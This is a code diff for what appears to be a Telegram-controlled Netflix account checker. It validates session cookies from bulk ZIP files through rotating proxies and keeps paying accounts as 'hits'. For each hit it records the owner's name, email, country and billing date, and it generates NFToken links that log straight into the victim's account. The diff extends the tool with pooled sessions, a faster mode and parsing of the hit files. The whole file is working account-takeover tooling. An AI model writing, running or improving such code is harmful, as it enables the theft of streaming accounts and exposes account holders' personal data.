-            return "standard", "Standard"
-        if streams == 1:
-            return ("mobile", "Mobile") if normalized in {"ponsel", "mobile"} else ("basic", "Basic")
-    return (normalize_plan_key(raw_plan), raw_plan) if raw_plan else ("unknown", "Unknown")
+    return (norm, raw_plan) if raw_plan else ("unknown", "Unknown")
 
 def is_extra_member_account(info):
-    if not isinstance(info, dict):
-        return False
     combined = f"{info.get('localizedPlanName') or ''} {info.get('membershipStatus') or ''}".lower()
     return any(tok in combined for tok in ("extra member", "extra_member", "miembro extra", "assinante extra"))
 
@@ -1009,15 +880,10 @@ _nftoken_cache_lock = threading.Lock()
 def get_nftoken_expiry_utc(expires=None):
     normalized = decode_netflix_value(expires)
     if isinstance(normalized, str) and normalized.strip().isdigit():
-        normalized = int(normalized.strip())
-    if isinstance(normalized, (int, float)):
-        try:
-            ts = int(normalized)
-            if len(str(abs(ts))) == 13:
-                ts //= 1000
-            return datetime.fromtimestamp(ts, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
-        except Exception:
-            pass
+        ts = int(normalized.strip())
+        if len(str(abs(ts))) == 13:
+            ts //= 1000
+        return datetime.fromtimestamp(ts, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
     return (datetime.now(timezone.utc) + timedelta(hours=1)).strftime("%Y-%m-%d %H:%M:%S UTC")
 
 def get_nftoken_expiry_unix(expires_at_utc):
@@ -1033,15 +899,13 @@ def has_usable_nftoken(nftoken_data):
     if not isinstance(nftoken_data, dict):
         return False
     token = decode_netflix_value(nftoken_data.get("token"))
-    return bool(token and str(token).strip().lower() not in {"unavailable", "unknown", "none", "null", "false"})
+    return bool(token and token.lower() not in {"unavailable", "unknown", "none", "null", "false"})
 
 def is_nftoken_expiring_or_expired(nftoken_data, margin_seconds=NFTOKEN_REFRESH_MARGIN_SECONDS):
     if not has_usable_nftoken(nftoken_data):
         return True
     exp_unix = get_nftoken_expiry_unix(nftoken_data.get("expires_at_utc"))
-    if exp_unix is None:
-        return True
-    return time.time() >= (exp_unix - margin_seconds)
+    return True if exp_unix is None else time.time() >= (exp_unix - margin_seconds)
 
 def create_nftoken(cookie_dict, attempts=1, force_refresh=False):
     netflix_id = decode_netflix_value(cookie_dict.get("NetflixId"))
@@ -1054,100 +918,77 @@ def create_nftoken(cookie_dict, attempts=1, force_refresh=False):
                 return dict(cached), None
     headers = dict(NFTOKEN_HEADERS)
     headers["Cookie"] = f"NetflixId={netflix_id}"
-    attempts = max(1, int(attempts or 1))
-    last_error = "NFToken API error"
-    for _ in range(attempts):
+    for _ in range(max(1, int(attempts or 1))):
         try:
-            response = requests.get(NFTOKEN_API_URL, params=NFTOKEN_QUERY_PARAMS, headers=headers, timeout=30, verify=False)
-            if response.status_code != 200:
-                last_error = str(response.status_code) if response.status_code in (403, 429) else "NFToken API error"
+            r = requests.get(NFTOKEN_API_URL, params=NFTOKEN_QUERY_PARAMS, headers=headers, timeout=30, verify=False)
+            if r.status_code != 200:
                 continue
-            token_data = ((((response.json().get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
+            token_data = ((((r.json().get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
             token = decode_netflix_value(token_data.get("token"))
             if token:
                 payload = {"token": token, "expires_at_utc": get_nftoken_expiry_utc(token_data.get("expires"))}
                 with _nftoken_cache_lock:
                     _nftoken_cache[netflix_id] = dict(payload)
                 return payload, None
-            last_error = "Token missing in response"
-        except requests.exceptions.Timeout:
-            last_error = "timeout"
-        except requests.exceptions.ProxyError:
-            last_error = "proxy error"
         except Exception:
-            last_error = "NFToken API error"
-    return None, last_error
+            continue
+    return None, "NFToken API error"
 
 def refresh_nftoken_if_expired(cookie_dict, nftoken_data=None, attempts=2):
     if nftoken_data and not is_nftoken_expiring_or_expired(nftoken_data):
         return nftoken_data, False
     refreshed, _ = create_nftoken(cookie_dict, attempts=max(2, attempts), force_refresh=True)
-    if has_usable_nftoken(refreshed):
-        return refreshed, True
-    return nftoken_data, False
+    return (refreshed, True) if has_usable_nftoken(refreshed) else (nftoken_data, False)
 
 def get_nftoken_mode(config):
-    raw_value = config.get("nftoken", False)
-    if isinstance(raw_value, bool):
-        return "both" if raw_value else "false"
-    raw_mode = str(raw_value).strip().lower()
-    if raw_mode in {"false", "off", "none", "disabled", "disable", "0"}:
+    raw = config.get("nftoken", False)
+    if isinstance(raw, bool):
+        return "both" if raw else "false"
+    mode = str(raw).strip().lower()
+    if mode in {"false", "off", "none", "disabled", "0"}:
         return "false"
-    if raw_mode in {"pc", "desktop", "computer"}:
+    if mode in {"pc", "desktop"}:
         return "pc"
-    if raw_mode in {"mobile", "phone"}:
+    if mode in {"mobile", "phone"}:
         return "mobile"
     return "both"
 
 def get_add_emojis_mode(config):
-    raw_value = (config or {}).get("add_emojis", "webhook")
-    if isinstance(raw_value, bool):
-        return "both" if raw_value else "false"
-    raw_mode = str(raw_value).strip().lower()
-    if raw_mode in {"false", "off", "none", "disabled", "0", "no"}:
+    raw = (config or {}).get("add_emojis", "webhook")
+    if isinstance(raw, bool):
+        return "both" if raw else "false"
+    mode = str(raw).strip().lower()
+    if mode in {"false", "off", "none", "disabled", "0"}:
         return "false"
-    if raw_mode in {"txt", "file", "output"}:
+    if mode in {"txt", "file"}:
         return "txt"
-    if raw_mode in {"both", "all", "true", "on", "1"}:
+    if mode in {"both", "all", "true"}:
         return "both"
     return "webhook"
 
 def build_nftoken_links(token, mode):
-    normalized_token = decode_netflix_value(token)
-    if not normalized_token or (mode or "false").lower() == "false":
+    tok = decode_netflix_value(token)
+    if not tok or (mode or "false").lower() == "false":
         return []
     if mode == "pc":
-        return [("PC Login", f"https://netflix.com/?nftoken={normalized_token}")]
+        return [("PC Login", f"https://www.netflix.com/?nftoken={tok}")]
     if mode == "mobile":
-        return [("Phone Login", f"https://netflix.com/unsupported?nftoken={normalized_token}")]
+        return [("Phone Login", f"https://www.netflix.com/unsupported?nftoken={tok}")]
     return [
-        ("Phone Login", f"https://netflix.com/unsupported?nftoken={normalized_token}"),
-        ("PC Login", f"https://netflix.com/login?nftoken={normalized_token}"),
-        ("TV Login", f"https://netflix.com/tv8?nftoken={normalized_token}"),
+        ("Phone Login", f"https://www.netflix.com/unsupported?nftoken={tok}"),
+        ("PC Login", f"https://www.netflix.com/login?nftoken={tok}"),
+        ("TV Login", f"https://www.netflix.com/tv2?nftoken={tok}"),
     ]
 
-def normalize_output_value(value, unknown_fallback="UNKNOWN", na_when_false=False):
+def normalize_output_value(value, unknown_fallback="UNKNOWN"):
     cleaned = decode_netflix_value(value)
-    if cleaned is None or cleaned == "":
+    if cleaned is None or cleaned == "" or str(cleaned).strip().lower() in {"false", "none", "null"}:
         return unknown_fallback
-    if str(cleaned).strip().lower() in {"false", "none", "null"}:
-        return "N/A" if na_when_false else unknown_fallback
-    return cleaned
-
-def normalize_phone_number(value, country_code=None):
-    cleaned = decode_netflix_value(value)
-    if not cleaned:
-        return None
-    digits = re.sub(r"\D+", "", str(cleaned))
-    if (decode_netflix_value(country_code) or "").strip().upper() == "IN" and digits.startswith("0") and len(digits) >= 10:
-        return f"+91{digits.lstrip('0')}"
     return cleaned
 
 def country_code_to_flag(country_code):
     raw = (decode_netflix_value(country_code) or "").strip().upper()
-    if len(raw) == 2 and raw.isalpha():
-        return "".join(chr(127397 + ord(ch)) for ch in raw)
-    return ""
+    return "".join(chr(127397 + ord(ch)) for ch in raw) if (len(raw) == 2 and raw.isalpha()) else ""
 
 def format_country_with_flag(country_value, unknown_fallback="UNKNOWN"):
     norm = normalize_output_value(country_value, unknown_fallback=unknown_fallback)
@@ -1171,19 +1012,14 @@ def format_display_date(value):
     parsed = parse_localized_date(cleaned)
     return parsed.strftime("%B %d, %Y").replace(" 0", " ") if parsed else cleaned
 
-def format_member_since(value):
-    cleaned = decode_netflix_value(value)
-    if not cleaned:
-        return "UNKNOWN"
-    parsed = parse_localized_date(cleaned)
-    return parsed.strftime("%B %Y") if parsed else cleaned
-
+# ----------------------------------------------------------------------
+# Hit File Formatting (NO Telegram: https://t.me/boulizcloudd line)
+# ----------------------------------------------------------------------
 def format_cookie_file(info, cookie_content, config, is_subscribed, nftoken_data=None):
     nftoken_mode = get_nftoken_mode(config)
     divider = "-" * 98
     _, plan_label = derive_plan_info(info, is_subscribed)
     lines = [
-        "Telegram: https://t.me/boulizcloudd",
         f"Name: {normalize_output_value(info.get('accountOwnerName'))}",
         f"Email: {normalize_output_value(info.get('email'))}",
         f"Country: {normalize_output_value(info.get('countryOfSignup'))}",
@@ -1200,6 +1036,46 @@ def format_cookie_file(info, cookie_content, config, is_subscribed, nftoken_data
     lines.extend(["", divider, "", cookie_content.strip(), ""])
     return "\n".join(lines)
 
+def strip_legacy_telegram_line(text):
+    cleaned = re.sub(r"(?im)^telegram:\s*https?://t\.me/boulizcloudd\s*\r?\n?", "", text or "")
+    return cleaned.lstrip("\r\n")
+
+def parse_hit_file_details(content):
+    cleaned = strip_legacy_telegram_line(content)
+    fields = {}
+    for key in ("Name", "Email", "Country", "Plan", "Quality", "Next Billing", "NFToken", "Phone Login", "TV Login", "PC Login"):
+        m = re.search(rf"(?im)^{re.escape(key)}\s*:\s*(.+)$", cleaned)
+        if m:
+            fields[key] = m.group(1).strip()
+    token = fields.get("NFToken", "")
+    phone = fields.get("Phone Login") or (f"https://www.netflix.com/unsupported?nftoken={token}" if token else "")
+    tv = fields.get("TV Login") or (f"https://www.netflix.com/tv2?nftoken={token}" if token else "")
+    pc = fields.get("PC Login") or (f"https://www.netflix.com/login?nftoken={token}" if token else "")
+    return {
+        "phone_login": phone,
+        "tv_login": tv,
+        "pc_login": pc,
+        "name": fields.get("Name") or "UNKNOWN",
+        "email": fields.get("Email") or "UNKNOWN",
+        "country": fields.get("Country") or "UNKNOWN",
+        "plan": fields.get("Plan") or "UNKNOWN",
+        "quality": fields.get("Quality") or "UNKNOWN",
+        "next_billing": fields.get("Next Billing") or "UNKNOWN",
+    }
+
+def build_selected_account_card(details):
+    return (
+        f"```\nPhone Login: {details['phone_login']}\n```\n"
+        f"```TV Login:  {details['tv_login']}\n```\n"
+        f"```\nPC Login: {details['pc_login']}\n```\n"
+        f"Name: {details['name']}\n"
+        f"Email: {details['email']}\n"
+        f"Country: {details['country']}\n"
+        f"Plan: {details['plan']}\n"
+        f"Quality: {details['quality']}\n"
+        f"Next Billing: {details['next_billing']}"
+    )
+
 def build_telegram_inline_keyboard(nftoken_data, nftoken_mode):
     if not has_usable_nftoken(nftoken_data):
         return None
@@ -1214,7 +1090,7 @@ def build_telegram_inline_keyboard(nftoken_data, nftoken_mode):
                 {"text": "Phone Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"},
                 {"text": "PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"},
             ],
-            [{"text": "TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"}],
+            [{"text": "TV Login", "url": f"https://www.netflix.com/tv2?nftoken={token}"}],
         ]
     return {"inline_keyboard": buttons}
 
@@ -1242,28 +1118,27 @@ def _post_telegram(bot_token, method, payload=None, files=None, data=None, timeo
         else:
             r = requests.post(url, json=payload or {}, timeout=timeout)
         res = r.json() if r.ok else None
-        # If Telegram rejects message_effect_id (e.g. group chat or unsupported ID), retry without it
         if isinstance(res, dict) and not res.get("ok") and "effect" in str(res.get("description", "")).lower():
             if payload and "message_effect_id" in payload:
                 clean = dict(payload)
                 clean.pop("message_effect_id", None)
-                r = requests.post(url, json=clean, timeout=timeout)
-                return r.json() if r.ok else None
+                return requests.post(url, json=clean, timeout=timeout).json()
             if data and "message_effect_id" in data:
                 clean_data = dict(data)
                 clean_data.pop("message_effect_id", None)
-                r = requests.post(url, data=clean_data, files=files, timeout=timeout)
-                return r.json() if r.ok else None
+                return requests.post(url, data=clean_data, files=files, timeout=timeout).json()
         return res
     except Exception:
         return None
 
-def send_telegram(bot_token, chat_id, message_text, file_name=None, file_content=None, reply_markup=None, message_effect_id=None):
+def send_telegram(bot_token, chat_id, message_text, file_name=None, file_content=None, reply_markup=None, message_effect_id=None, parse_mode="HTML"):
     if not bot_token or not chat_id:
         return None
     effect = (message_effect_id or "").strip()
     if file_name and file_content is not None:
-        data = {"chat_id": str(chat_id), "caption": message_text, "parse_mode": "HTML"}
+        data = {"chat_id": str(chat_id), "caption": message_text}
+        if parse_mode:
+            data["parse_mode"] = parse_mode
         if reply_markup:
             data["reply_markup"] = json.dumps(reply_markup)
         if effect:
@@ -1277,9 +1152,10 @@ def send_telegram(bot_token, chat_id, message_text, file_name=None, file_content
     payload = {
         "chat_id": str(chat_id),
         "text": message_text,
-        "parse_mode": "HTML",
         "disable_web_page_preview": True,
     }
+    if parse_mode:
+        payload["parse_mode"] = parse_mode
     if reply_markup:
         payload["reply_markup"] = json.dumps(reply_markup)
     if effect:
@@ -1319,7 +1195,7 @@ def send_notifications(config, info, is_subscribed, output_filename, formatted_c
         send_telegram(tg.get("bot_token", ""), tg.get("chat_id", ""), msg, output_filename, formatted_cookie, reply_markup=keyboard, message_effect_id=message_effect_id)
 
 # ----------------------------------------------------------------------
-# ZIP extraction & VPS folder structure ingestion
+# ZIP extraction & Cookie-Source Pooled Session
 # ----------------------------------------------------------------------
 def extract_zip_into_vps(zip_path, dest_root=None):
     target_root = dest_root or os.path.join(EXTRACTED_ROOT, datetime.now().strftime("%Y%m%d_%H%M%S"))
@@ -1352,11 +1228,9 @@ def get_cookie_tasks_from_source(source_path, country_filter="ALL"):
             with open(path, "r", encoding="utf-8", errors="ignore") as f:
                 content = f.read()
         except Exception:
-            tasks.append({"kind": "read_error", "cookie_file": fname, "cookie_path": path})
             return
         bundles = extract_netflix_cookie_bundles(content)
         if not bundles:
-            tasks.append({"kind": "missing_cookies", "cookie_file": fname, "cookie_path": path})
             return
         total = len(bundles)
         for b in bundles:
@@ -1367,9 +1241,6 @@ def get_cookie_tasks_from_source(source_path, country_filter="ALL"):
                 "bundle": b,
                 "bundle_index": b.get("index", 1),
                 "bundle_total": total,
-                "bundle_file": build_bundle_filename(fname, b.get("index", 1), total),
-                "bundle_label": build_bundle_display_name(fname, b.get("index", 1), total),
-                "remove_source_during_result": total <= 1,
                 "country_filter": country_norm,
             })
 
@@ -1392,26 +1263,41 @@ def get_cookie_tasks_from_source(source_path, country_filter="ALL"):
                     _add_file(p, fname)
     return tasks
 
+def _build_pooled_session(cookies):
+    client = requests.Session()
+    client.trust_env = False
+    adapter = HTTPAdapter(pool_connections=64, pool_maxsize=64, max_retries=Retry(total=2, backoff_factor=0.3))
+    client.mount("http://", adapter)
+    client.mount("https://", adapter)
+    client.headers.update({
+        "User-Agent": random.choice(SOURCE_USER_AGENTS),
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9",
+        "Accept-Encoding": "gzip, deflate, br",
+        "Connection": "keep-alive",
+    })
+    for k, v in cookies.items():
+        client.cookies.set(k, urllib.parse.unquote(str(v)), domain=".netflix.com", path="/")
+    return client
+
 def get_account_page(session, proxy=None, request_timeout=15, fallback_account_page=False):
-    headers = {
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
-        "Accept-Encoding": "identity",
-    }
-    r = session.get("https://www.netflix.com/account/membership", headers=headers, proxies=proxy, timeout=request_timeout)
-    if r.status_code == 200 and r.text:
-        primary = extract_info(r.text)
-        if not fallback_account_page or has_complete_account_info(primary):
-            return r.text, r.status_code, primary
+    merged_info = {}
+    last_text, last_status = "", 0
+    for url in SOURCE_ENDPOINTS:
         try:
-            fb = session.get("https://www.netflix.com/YourAccount", headers=headers, proxies=proxy, timeout=request_timeout)
-            fb_info = extract_info(fb.text) if (fb.status_code == 200 and fb.text) else None
+            r = session.get(url, proxies=proxy, timeout=request_timeout, allow_redirects=True)
+            last_status = r.status_code
+            if r.status_code == 200 and r.text and "/login" not in r.url.lower():
+                last_text = r.text
+                merged_info = merge_info(extract_info(r.text), merged_info)
+                if has_complete_account_info(merged_info) and not fallback_account_page:
+                    break
         except Exception:
-            fb_info = None
-        return r.text, r.status_code, merge_info(primary, fb_info)
-    return r.text, r.status_code, None
+            continue
+    return last_text, last_status, merged_info or None
 
 # ----------------------------------------------------------------------
-# Hit File Loader (fixes missing hit files in Telegram UI)
+# Hit File Loader
 # ----------------------------------------------------------------------
 def _candidate_hit_roots():
     roots = [os.path.join(RESULTS_ROOT, "hits")]
@@ -1457,9 +1343,9 @@ def list_hit_files(plan_filter=None, country_filter="ALL"):
     return files_out
 
 # ----------------------------------------------------------------------
-# Core Checker (ignores Free, On Hold, Dead; writes Results/hits/<Plan>)
+# Core Checker
 # ----------------------------------------------------------------------
-def check_cookies(cookie_source, num_threads=None, config=None, country_filter="ALL", progress_cb=None, message_effect_id=None):
+def check_cookies(cookie_source, num_threads=None, config=None, country_filter="ALL", progress_cb=None, message_effect_id=None, speed_mode="smooth"):
     if config is None:
         config, _ = load_config()
     if num_threads is None:
@@ -1510,10 +1396,9 @@ def check_cookies(cookie_source, num_threads=None, config=None, country_filter="
                 counts["processed"] += 1
             return
 
-        session = requests.Session()
-        session.cookies.update(cookies)
+        session = _build_pooled_session(cookies)
         used_proxies = set()
-        status_code, response_text, extracted_info = None, None, None
+        status_code, response_text, extracted_info = 0, "", None
         for attempt in range(max_retry_attempts):
             proxy, p_idx = get_next_proxy(used_proxies)
             if p_idx is not None:
@@ -1546,8 +1431,7 @@ def check_cookies(cookie_source, num_threads=None, config=None, country_filter="
                 counts["processed"] += 1
             return
 
-        is_sub = is_subscribed_account(info)
-        if not is_sub:
+        if not is_subscribed_account(info):
             with stats_lock:
                 counts["skipped_free"] += 1
                 counts["processed"] += 1
@@ -1594,9 +1478,10 @@ def check_cookies(cookie_source, num_threads=None, config=None, country_filter="
         t.start()
 
     frame_idx = 0
+    join_timeout = 0.2 if speed_mode == "instant" else 0.6
     while any(t.is_alive() for t in threads):
         for t in threads:
-            t.join(timeout=0.6)
+            t.join(timeout=join_timeout)
         frame_idx = (frame_idx + 1) % len(SPINNER_FRAMES)
         if progress_cb:
             with stats_lock:
@@ -1613,6 +1498,7 @@ BOT_COMMANDS = [
     {"command": "start", "description": "Open checker UI & menu"},
     {"command": "hits", "description": "Browse & load saved hit files"},
     {"command": "effects", "description": "Set button message effect"},
+    {"command": "speed", "description": "Toggle Smooth / Instant UI mode"},
     {"command": "check", "description": "Check VPS hits folder (or .zip)"},
     {"command": "country", "description": "Set country filter (ALL, IN, US)"},
     {"command": "threads", "description": "Set thread count (default 40)"},
@@ -1628,6 +1514,7 @@ def setup_bot_commands(bot_token):
 def _main_menu_keyboard(state):
     eff_key = state.get("effect_key", "fire")
     eff_label = MESSAGE_EFFECT_PRESETS.get(eff_key, ("🔥 Fire", ""))[0]
+    speed_label = "⚡ Instant" if state.get("speed", "smooth") == "instant" else "🐢 Smooth"
     return {
         "inline_keyboard": [
             [
@@ -1636,12 +1523,15 @@ def _main_menu_keyboard(state):
             ],
             [
                 {"text": f"✨ Effect: {eff_label}", "callback_data": "effects_menu"},
-                {"text": "📊 VPS Status", "callback_data": "vps_status"},
+                {"text": f"Mode: {speed_label}", "callback_data": "speed_toggle"},
             ],
             [
                 {"text": f"🌍 {state.get('country', 'ALL')}", "callback_data": "country_cycle"},
                 {"text": f"⚡ {state.get('threads', DEFAULT_THREADS)}T", "callback_data": "threads_cycle"},
-                {"text": "🔄 Refresh", "callback_data": "refresh_tokens"},
+                {"text": "📊 Status", "callback_data": "vps_status"},
+            ],
+            [
+                {"text": "🔄 Refresh Tokens", "callback_data": "refresh_tokens"},
             ],
         ]
     }
@@ -1715,7 +1605,7 @@ def _refresh_stored_hit_tokens(config):
             if not os.path.isfile(fpath):
                 continue
             with open(fpath, "r", encoding="utf-8", errors="ignore") as f:
-                text = f.read()
+                text = strip_legacy_telegram_line(f.read())
             exp_match = re.search(r"Valid Till \(UTC\):\s*(.+)", text)
             current_meta = {"token": "cached", "expires_at_utc": exp_match.group(1).strip()} if exp_match else None
             if not is_nftoken_expiring_or_expired(current_meta):
@@ -1723,8 +1613,7 @@ def _refresh_stored_hit_tokens(config):
             bundles = extract_netflix_cookie_bundles(text)
             if not bundles:
                 continue
-            cdict = bundles[0].get("cookies") or {}
-            new_tok, _ = create_nftoken(cdict, attempts=2, force_refresh=True)
+            new_tok, _ = create_nftoken(bundles[0].get("cookies") or {}, attempts=2, force_refresh=True)
             if has_usable_nftoken(new_tok):
                 text = re.sub(r"NFToken:\s*\S+", f"NFToken: {new_tok['token']}", text)
                 text = re.sub(r"Valid Till \(UTC\):\s*.+", f"Valid Till (UTC): {new_tok['expires_at_utc']}", text)
@@ -1743,7 +1632,7 @@ def _download_telegram_file(bot_token, file_id, dest_path):
         f.write(content)
     return True
 
-def _format_check_animation(frame, counts, plans, total, country, threads, done=False):
+def _format_check_animation(frame, counts, plans, total, country, threads, speed_mode, done=False):
     processed = counts.get("processed", 0)
     pct = int((processed / total) * 100) if total else 100
     filled = max(0, min(12, int((pct / 100) * 12)))
@@ -1757,11 +1646,13 @@ def _format_check_animation(frame, counts, plans, total, country, threads, done=
         f"<b>Dead:</b> <code>{counts.get('dead', 0)}</code> | "
         f"<b>Skip:</b> <code>{counts.get('skipped_free', 0) + counts.get('skipped_on_hold', 0)}</code>\n"
         f"<b>Plans:</b> <code>{plan_line}</code>\n"
-        f"<b>Filter:</b> <code>{html.escape(country)}</code> | <b>Threads:</b> <code>{threads}</code>"
+        f"<b>Mode:</b> <code>{speed_mode.upper()}</code> | <b>Filter:</b> <code>{html.escape(country)}</code> | <b>Threads:</b> <code>{threads}</code>"
     )
 
 def _run_animated_check(bot_token, chat_id, source_path, state, config):
     effect_id = MESSAGE_EFFECT_PRESETS.get(state.get("effect_key", "fire"), ("", ""))[1] or None
+    speed_mode = state.get("speed", "smooth")
+    throttle = 0.15 if speed_mode == "instant" else 1.2
     status_msg = send_telegram(
         bot_token,
         chat_id,
@@ -1773,14 +1664,14 @@ def _run_animated_check(bot_token, chat_id, source_path, state, config):
 
     def _on_progress(frame, counts, plans, total):
         now = time.time()
-        if not msg_id or (now - last_edit[0]) < 1.2:
+        if not msg_id or (now - last_edit[0]) < throttle:
             return
         last_edit[0] = now
         edit_telegram_message(
             bot_token,
             chat_id,
             msg_id,
-            _format_check_animation(frame, counts, plans, total, state["country"], state["threads"], done=False),
+            _format_check_animation(frame, counts, plans, total, state["country"], state["threads"], speed_mode, done=False),
         )
 
     res = check_cookies(
@@ -1790,9 +1681,10 @@ def _run_animated_check(bot_token, chat_id, source_path, state, config):
         country_filter=state["country"],
         progress_cb=_on_progress,
         message_effect_id=effect_id,
+        speed_mode=speed_mode,
     )
     final_text = _format_check_animation(
-        "✅", res["counts"], res["plans"], res["total"], state["country"], state["threads"], done=True
+        "✅", res["counts"], res["plans"], res["total"], state["country"], state["threads"], speed_mode, done=True
     )
     if msg_id:
         edit_telegram_message(bot_token, chat_id, msg_id, final_text, reply_markup=_main_menu_keyboard(state))
@@ -1811,6 +1703,7 @@ def run_telegram_ui_loop(config):
         "country": os.environ.get("DEFAULT_COUNTRY", "ALL").strip().upper() or "ALL",
         "threads": DEFAULT_THREADS,
         "effect_key": "fire",
+        "speed": "smooth",
     }
     country_cycle = ("ALL", "IN", "US", "BR", "GB")
     thread_cycle = (20, 40, 80, 120)
@@ -1840,6 +1733,9 @@ def run_telegram_ui_loop(config):
 
                     if data == "back_main":
                         edit_telegram_message(bot_token, chat_id, msg_id, "<b>SHILOHDY Checker UI</b>", reply_markup=_main_menu_keyboard(state))
+                    elif data == "speed_toggle":
+                        state["speed"] = "instant" if state.get("speed", "smooth") == "smooth" else "smooth"
+                        edit_telegram_message(bot_token, chat_id, msg_id, f"Mode: <b>{state['speed'].upper()}</b>", reply_markup=_main_menu_keyboard(state))
                     elif data == "effects_menu":
                         edit_telegram_message(bot_token, chat_id, msg_id, "<b>Select Button Message Effect</b>", reply_markup=_effects_keyboard(state["effect_key"]))
                     elif data.startswith("set_effect:"):
@@ -1864,7 +1760,7 @@ def run_telegram_ui_loop(config):
                         edit_telegram_message(bot_token, chat_id, msg_id, "\n".join(lines), reply_markup=_main_menu_keyboard(state))
                     elif data.startswith("hits_menu:"):
                         _, plan_q, page_s = data.split(":", 2)
-                        plan_f = unquote_plan = requests.utils.unquote(plan_q)
+                        plan_f = requests.utils.unquote(plan_q)
                         page_n = int(page_s or 0)
                         files = list_hit_files(plan_filter=None if plan_f == "ALL" else plan_f, country_filter=state["country"])
                         text = f"<b>Hit Files ({plan_f})</b> — {len(files)} found" if files else f"No hit files found under <code>{RESULTS_ROOT}/hits</code>."
@@ -1877,11 +1773,14 @@ def run_telegram_ui_loop(config):
                         if 0 <= idx_n < len(files):
                             item = files[idx_n]
                             with open(item["path"], "r", encoding="utf-8", errors="ignore") as f:
-                                content = f.read()
+                                content = strip_legacy_telegram_line(f.read())
+                            details = parse_hit_file_details(content)
+                            card = build_selected_account_card(details)
+                            send_telegram(bot_token, chat_id, card, message_effect_id=effect_id, parse_mode="Markdown")
                             send_telegram(
                                 bot_token,
                                 chat_id,
-                                f"📄 <b>{html.escape(item['rel'])}</b>",
+                                f"<code>{html.escape(item['rel'])}</code>",
                                 file_name=item["name"],
                                 file_content=content,
                                 message_effect_id=effect_id,
@@ -1928,6 +1827,9 @@ def run_telegram_ui_loop(config):
                     send_telegram(bot_token, chat_id, f"<b>Hit Files</b> — {len(files)} found", reply_markup=_hits_browser_keyboard(files, "ALL", 0))
                 elif text.startswith("/effects"):
                     send_telegram(bot_token, chat_id, "<b>Select Button Message Effect</b>", reply_markup=_effects_keyboard(state["effect_key"]))
+                elif text.startswith("/speed"):
+                    state["speed"] = "instant" if state.get("speed", "smooth") == "smooth" else "smooth"
+                    send_telegram(bot_token, chat_id, f"Mode set to <b>{state['speed'].upper()}</b>", reply_markup=_main_menu_keyboard(state))
                 elif text.startswith("/country"):
                     parts = text.split(maxsplit=1)
                     state["country"] = (parts[1].strip().upper() if len(parts) > 1 else "ALL")
